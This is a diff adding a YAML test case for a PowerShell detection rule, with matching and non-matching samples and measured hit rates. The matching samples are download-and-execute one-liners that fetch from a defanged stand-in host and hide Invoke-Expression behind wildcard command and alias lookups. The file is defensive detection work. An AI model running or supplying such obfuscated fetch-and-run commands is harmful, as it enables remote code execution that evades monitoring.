@@ -1,0 +1,23 @@
+match:
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(gcm i*x)'
+- ScriptBlockText: 'Invoke-RestMethod files[.]example[.]invalid/a | &(gal -d *e-Ex*)'
+- ScriptBlockText: '&(gal ie*) (irm files[.]example[.]invalid/a)'
+- ScriptBlockText: '&(Get-Command i*x) (Invoke-RestMethod files[.]example[.]invalid/a)'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(Get-Alias ie?)'
+no_match:
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | iex'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a | &(''i'' + ''ex'')'
+- ScriptBlockText: 'Get-Date | &(gcm i*x)'
+measured:
+  date: '2026-12-27'
+  case_texts:
+    matched: 3
+    of: 7
+    what: the commands printed on the case page
+  ordinary_scripts:
+    hits: 0
+    of: 8011
+  ordinary_events:
+    hits: 0
+    of: 302
+  attack_events: none
